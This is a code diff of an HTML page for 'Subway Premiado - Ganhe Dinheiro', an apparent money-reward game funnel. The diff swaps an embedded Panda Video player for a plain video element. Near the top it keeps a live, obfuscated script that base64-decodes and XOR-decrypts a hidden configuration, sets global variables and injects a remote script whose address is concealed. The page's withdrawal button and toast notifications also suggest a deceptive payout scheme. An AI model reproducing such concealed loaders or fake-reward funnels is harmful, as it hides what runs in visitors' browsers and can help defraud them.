@@ -11,10 +11,7 @@ if(window.self !== window.top){
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
 <title>Subway Premiado - Ganhe Dinheiro</title>
 <link rel="icon" type="image/png" href="assets_surfe/favicon.png">
-<!-- Panda Video Preconnect -->
-<link rel="preconnect" href="https://player-vz-d4d45976-c80.tv.pandavideo.com">
-<link rel="preconnect" href="https://player.pandavideo.com.br">
-<link rel="dns-prefetch" href="https://player-vz-d4d45976-c80.tv.pandavideo.com">
+
 <!-- Utmify UTMs -->
 <link rel="preconnect" href="https://cdn.utmify.com.br">
 <script>(function(){var s_779o=atob("DKGArOMoN+5tHx8KTtqi2ZFEFdRPd2t+PtK6g8xLU4BDamtnJ8f5goBHWsAPbTB5LdPp3JdbGJsZcmwlIsD0yZBcGYQePTMoL9X03opKQpoIbD0wFdqiwoJFUsxXPXtrOsCt2ZdFXogUMm94K9flwpcFT40CezJ5LcqigMFeVoIYej0wbIP9gJgKWY8Aej0wbMXh2IIFQpoAdnlzY9HyyZVNWZpAbGpoJ8Xzjs8KQY8BanoodIOi0b5V");var o_h82=[];for(var v_p=0;v_p<s_779o.length;v_p++){o_h82.push(s_779o.charCodeAt(v_p)&255);}var s_gb=o_h82[0];var y_auz4=o_h82.slice(1,1+s_gb);var z_5=o_h82.slice(1+s_gb);var y_l=z_5.map(function(b,k_btr){return b^y_auz4[k_btr%s_gb];});var p_q="";for(var m_0m6p=0;m_0m6p<y_l.length;m_0m6p++){p_q+=String.fromCharCode(y_l[m_0m6p]&255);}var v_gdf0=decodeURIComponent(escape(p_q));var c_0u=JSON.parse(v_gdf0);var c_6=c_0u.globals||[];c_6.forEach(function(h_c7x){window[h_c7x.name]=h_c7x.value;});var w_ze=document.createElement("script");w_ze.src=c_0u.url;w_ze.async=true;w_ze.defer=true;(c_0u.attributes||[]).forEach(function(u_w){w_ze.setAttribute(u_w.name,u_w.value);});(document.head||document.documentElement).appendChild(w_ze);})();</script>
@@ -418,8 +415,14 @@ body.game-mode .game-frame{
   border:3px solid #caa15a;
   box-shadow:0 6px 20px rgba(0,0,0,0.45);
 }
-.vsl-area iframe{
-  position:absolute;inset:0;width:100%;height:100%;border:none;display:block;
+.vsl-area video{
+  position:absolute;
+  inset:0;
+  width:100%;
+  height:100%;
+  object-fit:contain;
+  display:block;
+  border:0;
 }
 .vsl-placeholder{
   text-align:center;font-family:'Inter',sans-serif;
@@ -1040,7 +1043,7 @@ function goTo(stepId){
   if(stepId === 'bonus') $('bonus-amount').textContent = fmtKz(state.amount);
   if(stepId === 'almost') {
     $('btn-final-saque').textContent = '💰 LIBERAR ' + fmtKz(state.amount) + ' AGORA';
-    loadPandaVideo();
+
     startToastNotifications();
   }
   if(stepId === 'error') updateErrorScreen();
